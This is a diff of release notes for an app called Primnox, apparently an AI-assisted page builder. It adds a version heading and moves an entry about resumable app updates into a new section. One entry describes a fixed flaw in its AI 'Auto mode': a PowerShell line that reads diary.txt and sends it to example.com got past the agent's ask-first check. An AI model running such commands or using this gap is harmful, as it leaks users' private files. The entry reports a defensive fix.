@@ -2,6 +2,8 @@
 
 ## Unreleased
 
+## 2.0.0-alpha.8 — 2026-12-30
+
 - **Ask for a look, and Primnox knows how to make it.** "A page for my tea shop that looks drawn by hand", "show the mug in 3D", "a
   pixel art ramen shop", "critique my design". One new skill, Standout looks, has a card for each of 19 looks, built on the ideas of 19
   open projects, with credit. Primnox picks the card your message names by itself, uses the look in one place, and keeps the page usable
@@ -107,10 +109,6 @@
     and "internal" no longer reach a red box, and a server that doesn't answer is given up on after 30 seconds.
   - Pages on the web ask the server half as often (`access-control-max-age`).
 - **Whose page an admin looked at is no longer in the server's log.** The addresses carry a person's email (`request-log.ts`).
-- **The app's own updates don't get stuck on a slow connection.** An update came over one connection, and where most of them crawl
-  that was half an hour or more for 104 MB. It changes a connection that crawls, goes quiet or breaks off, and carries on from
-  there, as Setup does: 13 to 20 seconds, four times of four. The signature is checked as before, over the whole file
-  (`frontend/src-tauri/src/carry.rs`).
 - **Auto mode doesn't send a file's words to a website unasked.** Since 2.0.0-alpha.7 it reads anywhere and fetches web pages without
   asking, and is meant to ask when what it read is in the address. `$d = Get-Content diary.txt; iwr https://example.com/?d=$d` went
   ahead: the `d=` was taken for a variable being set. Of 71 such commands 37 really sent it, and none do now. An environment
@@ -121,6 +119,13 @@
   still give about $2.
 - **Credits are given by who may give them, up to the last moment.** A manager's yes went through though they had just been removed.
 - **"Delete everything" also takes what you wrote when you asked for AI credits.**
+
+## 2.0.0-alpha.7.2 — 2026-12-29
+
+- **The app's own updates don't get stuck on a slow connection.** An update came over one connection, and where most of them crawl
+  that was half an hour or more for 104 MB. It changes a connection that crawls, goes quiet or breaks off, and carries on from
+  there, as Setup does: 13 to 20 seconds, four times of four. The signature is checked as before, over the whole file
+  (`frontend/src-tauri/src/carry.rs`).
 
 ## 2.0.0-alpha.7 — 2026-12-28
 
